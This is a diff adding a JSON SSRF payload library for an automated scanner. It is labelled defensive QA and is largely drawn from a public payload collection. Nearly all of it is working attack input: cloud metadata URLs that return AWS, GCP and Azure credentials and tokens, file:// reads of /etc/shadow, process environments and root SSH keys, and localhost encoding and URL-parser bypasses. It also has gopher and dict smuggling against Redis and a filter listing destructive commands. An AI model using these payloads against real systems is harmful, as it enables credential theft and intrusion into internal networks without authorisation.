@@ -1,0 +1,640 @@
+{
+  "metadata": {
+    "name": "Ragnarok SSRF Payload Library",
+    "author": "BeardedVikingTX | Bearded Viking",
+    "company": "Valhalla Security Labs",
+    "version": "1.0.0",
+    "category": "Server-Side Request Forgery Detection & Verification",
+    "classification": "Defensive QA & Regression Audit",
+    "execution_mode": "controlled_staging_and_offline_audit",
+    "schema_version": "1.0",
+    "source": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery",
+    "description": "Tiered SSRF payload library. Tier 0 cases are cheap probes run against every parameter; Tier 1 cases are the deep library, run only when Tier 0 detects a signal. Each case carries verification metadata so stage 9 can classify findings (confidence, severity, CWE, CRT) and estimate rewards automatically.",
+    "changelog": [
+      {"version": "1.0.0", "note": "Initial library — tiered scanning, cloud metadata, protocol smuggling, parser bypass, header-based"}
+    ]
+  },
+  "safety": {
+    "network_requests": true,
+    "database_modifications": false,
+    "external_callbacks": false,
+    "authentication_attempts": false,
+    "security_control_evasion": false,
+    "state_modifying_payloads_disabled": true
+  },
+  "verification_rules": {
+    "confidence_levels": {
+      "high": "Direct content disclosure (cloud metadata, local file content, identifiable internal service)",
+      "medium": "App-attempted-fetch signal (connection error only in payload response, not baseline) or strong behavioral differential",
+      "low": "Anomalous response worth manual review",
+      "none": "No signal detected"
+    },
+    "severity_mapping": {
+      "critical": "Cloud metadata credentials retrieved, internal service RCE, or sensitive file disclosure",
+      "high": "Direct internal service access, local file disclosure, or SSRF into privileged internal network",
+      "medium": "SSRF confirmed (app attempted fetch to internal IP) but limited observable impact",
+      "low": "Weak behavioral signal, needs manual verification"
+    },
+    "crt_categories": {
+      "ssrf": "Server-Side Request Forgery",
+      "ssrf_cloud_metadata": "SSRF — Cloud Metadata Exposure",
+      "ssrf_internal_network": "SSRF — Internal Network Access"
+    }
+  },
+  "test_cases": [
+
+    {
+      "id": "RGN-SSRF-PROBE-001",
+      "name": "Tier-0 Probe — Localhost Connection Attempt",
+      "tier": 0,
+      "enabled": true,
+      "category": "entry_point_detection",
+      "subcategory": "localhost_probe",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Send URLs pointing at localhost ports that should immediately refuse. If the response contains a connection-error signature that isn't in the baseline, the app attempted a fetch — SSRF surface confirmed as reachable.",
+      "input": [
+        "http://127.0.0.1:1",
+        "http://127.0.0.1:2",
+        "http://[::1]:1",
+        "http://0.0.0.0:1"
+      ],
+      "verification": {
+        "success_indicators": [
+          "connection refused", "connection timed out", "could not connect",
+          "failed to connect", "network is unreachable", "no route to host"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": [
+          "invalid url", "not a valid url", "url not allowed", "blocked url",
+          "url validation failed", "scheme not allowed"
+        ],
+        "confidence_weights": {
+          "error_signature_match": 0.8,
+          "status_diff": 0.3,
+          "length_diff": 0.2
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "Weakest-but-cheapest probe. Runs on every parameter. A false response ('connection refused') that isn't in baseline is a strong SSRF signal."
+    },
+
+    {
+      "id": "RGN-SSRF-PROBE-002",
+      "name": "Tier-0 Probe — AWS Metadata Quick Check",
+      "tier": 0,
+      "enabled": true,
+      "category": "cloud_metadata_aws",
+      "subcategory": "quick_probe",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_cloud_metadata"},
+      "description": "Direct AWS metadata endpoint probe. If the target is hosted on AWS and SSRF works, response contains live metadata markers.",
+      "input": [
+        "http://169.254.169.254/latest/meta-data/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "ami-id", "instance-id", "security-credentials",
+          "placement/availability-zone", "reservation-id", "iam/info"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": [
+          "invalid url", "url not allowed", "blocked url", "url validation failed"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.7,
+          "status_diff": 0.3
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "On AWS EC2/ECS/Lambda, 169.254.169.254 serves IAM credentials via /latest/meta-data/iam/security-credentials/. Any response body containing ami-id is a critical finding."
+    },
+
+    {
+      "id": "RGN-SSRF-PROBE-003",
+      "name": "Tier-0 Probe — File Protocol Quick Check",
+      "tier": 0,
+      "enabled": true,
+      "category": "protocol_smuggling",
+      "subcategory": "file_quick",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "file:// protocol probe. If /etc/passwd content is returned, local file read confirmed.",
+      "input": [
+        "file:///etc/passwd",
+        "file:///etc/hostname"
+      ],
+      "verification": {
+        "success_indicators": [
+          "root:x:0:0:", "daemon:x:", "nobody:x:", "/bin/bash", "/bin/sh"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": [
+          "unsupported protocol", "invalid scheme", "scheme not allowed",
+          "only http", "protocol not supported", "url not allowed"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "status_diff": 0.2
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "File protocol support is common on PHP, Java, and older Python HTTP clients. A successful /etc/passwd read is high-severity on its own and often leads to full LFI."
+    },
+
+    {
+      "id": "RGN-SSRF-PROBE-004",
+      "name": "Tier-0 Probe — External URL Baseline",
+      "tier": 0,
+      "enabled": true,
+      "category": "entry_point_detection",
+      "subcategory": "external_baseline",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Send a public URL to compare against internal probes. If responses differ (external succeeds, localhost fails), app is fetching → SSRF surface. This is a differential baseline, not a payload per se.",
+      "input": [
+        "http://example.com/",
+        "https://example.com/"
+      ],
+      "verification": {
+        "success_indicators": [],
+        "inconclusive_indicators": ["status_diff", "length_diff", "content_differs_from_internal"],
+        "false_positive_patterns": ["invalid url", "url not allowed", "blocked url"],
+        "confidence_weights": {
+          "status_diff": 0.2,
+          "length_diff": 0.2
+        },
+        "suggested_severity": "low"
+      },
+      "notes": "Used only to establish a baseline. The actual signal is when internal probes differ from this external baseline."
+    },
+
+    {
+      "id": "RGN-SSRF-LOCALHOST-001",
+      "name": "Localhost Bypass — IP Encoding Variants",
+      "tier": 1,
+      "enabled": true,
+      "category": "localhost_bypass",
+      "subcategory": "ip_encoding",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Reach 127.0.0.1 via decimal, hex, octal, and IPv6 encodings. Defeats URL parsers and WAFs that only block the literal '127.0.0.1'.",
+      "input": [
+        "http://2130706433",
+        "http://0x7f000001",
+        "http://017700000001",
+        "http://127.1",
+        "http://127.0.1",
+        "http://0177.0.0.1",
+        "http://0x7f.0.0.1",
+        "http://0177.0000.0000.0001",
+        "http://[::ffff:127.0.0.1]",
+        "http://[0:0:0:0:0:ffff:127.0.0.1]",
+        "http://[::1]",
+        "http://[0000::1]",
+        "http://127.0.0.1%00.example.com",
+        "http://127.0.0.1.nip.io",
+        "http://127.0.0.1.sslip.io"
+      ],
+      "verification": {
+        "success_indicators": [
+          "connection refused", "connection timed out", "could not connect",
+          "internal server error", "localhost"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": [
+          "invalid url", "not a valid url", "blocked", "url not allowed"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 0.9,
+          "error_signature_match": 0.6,
+          "status_diff": 0.3
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Many URL validators only check the literal string '127.0.0.1'. These encodings defeat string-matching protections while still resolving to loopback."
+    },
+
+    {
+      "id": "RGN-SSRF-LOCALHOST-002",
+      "name": "Localhost Port Discovery — Common Services",
+      "tier": 1,
+      "enabled": true,
+      "category": "localhost_bypass",
+      "subcategory": "port_scan",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_internal_network"},
+      "description": "Probe common internal ports. A service banner or content match reveals internal service exposure.",
+      "input": [
+        "http://127.0.0.1:22",
+        "http://127.0.0.1:80",
+        "http://127.0.0.1:443",
+        "http://127.0.0.1:3306",
+        "http://127.0.0.1:5432",
+        "http://127.0.0.1:6379",
+        "http://127.0.0.1:8080",
+        "http://127.0.0.1:9200",
+        "http://127.0.0.1:27017"
+      ],
+      "verification": {
+        "success_indicators": [
+          "SSH-2.0-", "redis_version:", "cluster_name",
+          "mongodb", "mysql", "elasticsearch", "docker"
+        ],
+        "inconclusive_indicators": ["connection refused", "status_diff", "length_diff"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "internal_service_match": 1.0,
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.5,
+          "status_diff": 0.3
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Ports 6379 (Redis), 9200 (Elasticsearch), 27017 (Mongo) at localhost are the classic high-value targets — often unauthenticated and full-disclosure."
+    },
+
+    {
+      "id": "RGN-SSRF-CLOUD-AWS-001",
+      "name": "AWS Metadata — Full Endpoint Sweep",
+      "tier": 1,
+      "enabled": true,
+      "category": "cloud_metadata_aws",
+      "subcategory": "full_sweep",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_cloud_metadata"},
+      "description": "Full AWS IMDS metadata sweep including the IAM security-credentials endpoint (critical if exposed).",
+      "input": [
+        "http://169.254.169.254/latest/meta-data/",
+        "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "http://169.254.169.254/latest/meta-data/iam/info",
+        "http://169.254.169.254/latest/meta-data/instance-id",
+        "http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance",
+        "http://169.254.169.254/latest/user-data",
+        "http://169.254.169.254/latest/dynamic/instance-identity/document",
+        "http://[fd00:ec2::254]/latest/meta-data/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "ami-id", "instance-id", "security-credentials",
+          "placement", "reservation-id", "public-ipv4",
+          "AccessKeyId", "SecretAccessKey", "Token", "Expiration"
+        ],
+        "inconclusive_indicators": ["connection refused", "connection timed out"],
+        "false_positive_patterns": [
+          "invalid url", "blocked", "url not allowed", "scheme not allowed"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.6
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "If /iam/security-credentials/ returns an IAM role name followed by AccessKeyId/SecretAccessKey/Token — that's a CRITICAL finding. Those credentials grant the EC2 instance's full role permissions."
+    },
+
+    {
+      "id": "RGN-SSRF-CLOUD-GCP-001",
+      "name": "GCP Metadata — Full Sweep",
+      "tier": 1,
+      "enabled": true,
+      "category": "cloud_metadata_gcp",
+      "subcategory": "full_sweep",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_cloud_metadata"},
+      "description": "Google Cloud metadata endpoint. Note: requires the Metadata-Flavor: Google header — stage 9 sends this header automatically when cloud-metadata cases are tested.",
+      "input": [
+        "http://metadata.google.internal/computeMetadata/v1/",
+        "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+        "http://metadata.google.internal/computeMetadata/v1/project/project-id",
+        "http://metadata.google.internal/computeMetadata/v1/instance/attributes/",
+        "http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token"
+      ],
+      "verification": {
+        "success_indicators": [
+          "computeMetadata", "project-id", "service-accounts",
+          "numeric-project-id", "access_token", "instance/service-accounts"
+        ],
+        "inconclusive_indicators": ["connection refused", "connection timed out"],
+        "false_positive_patterns": [
+          "invalid url", "blocked", "url not allowed",
+          "missing metadata-flavor header"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.6
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "GCP requires the Metadata-Flavor: Google request header. Stage 9's cloud-metadata probe path injects this header automatically for GCP payloads."
+    },
+
+    {
+      "id": "RGN-SSRF-CLOUD-AZURE-001",
+      "name": "Azure Metadata — Full Sweep",
+      "tier": 1,
+      "enabled": true,
+      "category": "cloud_metadata_azure",
+      "subcategory": "full_sweep",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_cloud_metadata"},
+      "description": "Azure IMDS. Requires the Metadata: true header — stage 9 injects this for Azure payloads.",
+      "input": [
+        "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+        "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+        "http://169.254.169.254/metadata/instance/compute?api-version=2021-02-01"
+      ],
+      "verification": {
+        "success_indicators": [
+          "Microsoft.Compute", "vmId", "subscriptionId",
+          "resourceGroupName", "osType", "access_token"
+        ],
+        "inconclusive_indicators": ["connection refused", "connection timed out"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.6
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Azure requires the Metadata: true header. The identity/oauth2/token endpoint can return managed-identity access tokens — full cloud compromise."
+    },
+
+    {
+      "id": "RGN-SSRF-CLOUD-OTHER-001",
+      "name": "Other Cloud Metadata",
+      "tier": 1,
+      "enabled": true,
+      "category": "cloud_metadata_other",
+      "subcategory": "other_providers",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_cloud_metadata"},
+      "description": "Alibaba, DigitalOcean, and Oracle metadata endpoints.",
+      "input": [
+        "http://100.100.100.200/latest/meta-data/",
+        "http://100.100.100.200/latest/meta-data/instance-id",
+        "http://169.254.169.254/metadata/v1/",
+        "http://169.254.169.254/metadata/v1/id",
+        "http://169.254.169.254/opc/v1/instance/",
+        "http://169.254.169.254/opc/v2/instance/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "droplet_id", "public_keys", "region-id",
+          "image-id", "oci-", "canonical-region"
+        ],
+        "inconclusive_indicators": ["connection refused", "connection timed out"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.5
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Alibaba metadata (100.100.100.200) is unique to Alibaba Cloud. DigitalOcean and Oracle use 169.254.169.254 with provider-specific paths."
+    },
+
+    {
+      "id": "RGN-SSRF-INTERNAL-001",
+      "name": "RFC1918 Internal Network Access",
+      "tier": 1,
+      "enabled": true,
+      "category": "internal_network",
+      "subcategory": "rfc1918",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf_internal_network"},
+      "description": "Probe RFC1918 private IP ranges for internal services. Common on cloud VPCs — the standard 10.0.0.0/8 is the most common internal network.",
+      "input": [
+        "http://10.0.0.1/",
+        "http://10.0.0.2/",
+        "http://10.0.0.1:80/",
+        "http://10.0.0.1:8080/",
+        "http://172.16.0.1/",
+        "http://192.168.0.1/",
+        "http://192.168.1.1/",
+        "http://192.168.1.1:80/",
+        "http://10.255.255.1/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "connection refused", "connection timed out",
+          "internal", "unauthorized", "admin"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 0.9,
+          "error_signature_match": 0.5,
+          "status_diff": 0.3
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "10.255.255.1 is a non-routable IP that causes a timeout — if the app hangs on this payload, it's proof the fetch is happening."
+    },
+
+    {
+      "id": "RGN-SSRF-PROTOCOL-FILE-001",
+      "name": "Protocol Smuggling — file://",
+      "tier": 1,
+      "enabled": true,
+      "category": "protocol_smuggling",
+      "subcategory": "file_protocol",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "file:// protocol with common sensitive paths. A successful read leaks local filesystem content.",
+      "input": [
+        "file:///etc/passwd",
+        "file:///etc/shadow",
+        "file:///etc/hosts",
+        "file:///etc/hostname",
+        "file:///proc/self/environ",
+        "file:///proc/self/cmdline",
+        "file:///proc/self/status",
+        "file:///root/.ssh/id_rsa"
+      ],
+      "verification": {
+        "success_indicators": [
+          "root:x:0:0:", "daemon:x:", "nobody:x:",
+          "PATH=", "HOSTNAME=", "BEGIN RSA PRIVATE KEY",
+          "BEGIN OPENSSH PRIVATE KEY", "ssh-rsa"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": [
+          "unsupported protocol", "invalid scheme", "scheme not allowed",
+          "only http", "protocol not supported"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "status_diff": 0.2
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "file:// is a straightforward SSRF-to-LFI escalation. /etc/passwd disclosure alone is often rated medium; combined with /proc/self/environ or .ssh keys it's high."
+    },
+
+    {
+      "id": "RGN-SSRF-PROTOCOL-GOPHER-001",
+      "name": "Protocol Smuggling — Gopher (State-Modifying, Disabled)",
+      "tier": 1,
+      "enabled": false,
+      "category": "protocol_smuggling",
+      "subcategory": "gopher",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Gopher protocol allows arbitrary TCP bytes to internal services. DANGEROUS: can modify Redis/Memcached keys, trigger SSH auth attempts, or exploit internal HTTP services. Disabled by default — opt in via config.ssrf.allow_destructive=true.",
+      "input": [
+        "gopher://127.0.0.1:6379/_INFO",
+        "gopher://127.0.0.1:6379/_CONFIG%20GET%20dir",
+        "gopher://127.0.0.1:6379/_PING",
+        "gopher://127.0.0.1:11211/_stats"
+      ],
+      "verification": {
+        "success_indicators": [
+          "redis_version:", "config", "STAT pid", "memcached"
+        ],
+        "inconclusive_indicators": ["connection refused", "status_diff"],
+        "false_positive_patterns": ["unsupported protocol", "scheme not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "Disabled by default. Gopher payloads can modify Redis keys, trigger writes to disk, and exploit internal services. Only enable via cfg.ssrf.allow_destructive=true on targets where you have explicit written authorization for state-modifying tests."
+    },
+
+    {
+      "id": "RGN-SSRF-PROTOCOL-OTHER-001",
+      "name": "Protocol Smuggling — dict / ldap / tftp",
+      "tier": 1,
+      "enabled": true,
+      "category": "protocol_smuggling",
+      "subcategory": "other_protocols",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Other URL schemes supported by many HTTP clients (Java, Python, PHP). Can reveal internal service fingerprints via error messages.",
+      "input": [
+        "dict://127.0.0.1:6379/info",
+        "dict://127.0.0.1:11211/stats",
+        "ldap://127.0.0.1:389/",
+        "netdoc://127.0.0.1/",
+        "jar:file:///etc/passwd!/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "redis_version:", "STAT pid", "ldap", "protocol error"
+        ],
+        "inconclusive_indicators": ["status_diff", "connection refused"],
+        "false_positive_patterns": [
+          "unsupported protocol", "scheme not allowed", "invalid scheme"
+        ],
+        "confidence_weights": {
+          "direct_content_match": 0.9,
+          "error_signature_match": 0.4
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "dict:// to Redis is a known state-modifying technique — treat findings as medium and do not follow up. jar:file:// is Java-specific and reads local files."
+    },
+
+    {
+      "id": "RGN-SSRF-PARSER-001",
+      "name": "URL Parser Confusion",
+      "tier": 1,
+      "enabled": true,
+      "category": "url_parser_bypass",
+      "subcategory": "confusion",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Payloads that defeat URL parsers using @, #, backslash, and IP/host ambiguity. Variants that some languages (Python, Java) parse as the 'wrong' host.",
+      "input": [
+        "http://127.0.0.1@example.com/",
+        "http://example.com@127.0.0.1/",
+        "http://[::1]@127.0.0.1/",
+        "http://127.0.0.1#@example.com/",
+        "http://example.com\\@127.0.0.1/",
+        "http://127.0.0.1\\example.com/",
+        "http://127.0.0.1%00.example.com/",
+        "http://127.0.0.1%09.example.com/",
+        "http://127.0.0.1:80@example.com/",
+        "http://[0:0:0:0:0:ffff:7f00:1]/"
+      ],
+      "verification": {
+        "success_indicators": [
+          "connection refused", "connection timed out",
+          "internal", "unauthorized"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 0.9,
+          "error_signature_match": 0.5,
+          "status_diff": 0.3
+        },
+        "suggested_severity": "medium"
+      },
+      "notes": "Parser confusion defeats validators that parse the URL one way and the HTTP client another. Behavior varies by language — the signal is a difference from the naive-parse baseline."
+    },
+
+    {
+      "id": "RGN-SSRF-HEADER-001",
+      "name": "Header-Based SSRF",
+      "tier": 1,
+      "enabled": true,
+      "category": "header_based",
+      "subcategory": "trust_headers",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "Headers many backends trust for URL fetching (X-Forwarded-For, X-Real-IP, X-Forwarded-Host, Referer). Some apps fetch thumbnails, avatars, or page previews based on these headers.",
+      "input": [
+        "127.0.0.1",
+        "localhost",
+        "http://127.0.0.1/",
+        "http://169.254.169.254/latest/meta-data/",
+        "::1"
+      ],
+      "verification": {
+        "success_indicators": [
+          "ami-id", "instance-id", "security-credentials",
+          "connection refused", "internal"
+        ],
+        "inconclusive_indicators": ["status_diff", "length_diff"],
+        "false_positive_patterns": ["invalid url", "blocked", "url not allowed"],
+        "confidence_weights": {
+          "direct_content_match": 1.0,
+          "error_signature_match": 0.6
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "Stage 9 injects these values into X-Forwarded-For, X-Real-IP, X-Forwarded-Host, Referer, and Host headers. Most apps ignore them, but a few (image proxies, link unfurlers) fetch from them."
+    },
+
+    {
+      "id": "RGN-SSRF-OAST-001",
+      "name": "Out-of-Band — DNS Callback (Disabled)",
+      "tier": 1,
+      "enabled": false,
+      "category": "out_of_band",
+      "subcategory": "dns_callback",
+      "classification": {"family": "SSRF", "cwe": "CWE-918", "crt_category": "ssrf"},
+      "description": "DNS-based callback via an external collaborator. The cleanest SSRF signal — a callback arriving from the target's IP proves the fetch happened. Requires a collaborator (Burp, interact.sh). Disabled by default.",
+      "input": [
+        "http://{{OAST_DOMAIN}}/ssrf-probe",
+        "https://{{OAST_DOMAIN}}/ssrf-probe",
+        "//{{OAST_DOMAIN}}/ssrf-probe"
+      ],
+      "verification": {
+        "success_indicators": ["callback_received", "dns_query_logged"],
+        "inconclusive_indicators": ["no_callback"],
+        "confidence_weights": {"callback": 1.0},
+        "suggested_severity": "high"
+      },
+      "notes": "Disabled by default. Configure ssrf.oast_domain in config.yaml to enable. {{OAST_DOMAIN}} is substituted at runtime with the configured collaborator domain. If a DNS or HTTP callback arrives from the target, SSRF is confirmed with zero ambiguity."
+    }
+
+  ],
+  "global_assertions": {
+    "no_database_error_disclosure": true,
+    "no_stack_trace_disclosure": true,
+    "no_unhandled_exception": true,
+    "no_unexpected_state_change": true,
+    "no_sensitive_data_in_logs": true
+  },
+  "destructive_payload_filter": {
+    "note": "Payloads matching these patterns can modify internal state. Stage 9 skips them unless cfg.ssrf.allow_destructive is true.",
+    "patterns": [
+      "gopher://",
+      "dict://",
+      "DROP ",
+      "DELETE ",
+      "FLUSHALL",
+      "CONFIG SET",
+      "SHUTDOWN"
+    ],
+    "override_required": true
+  }
+}
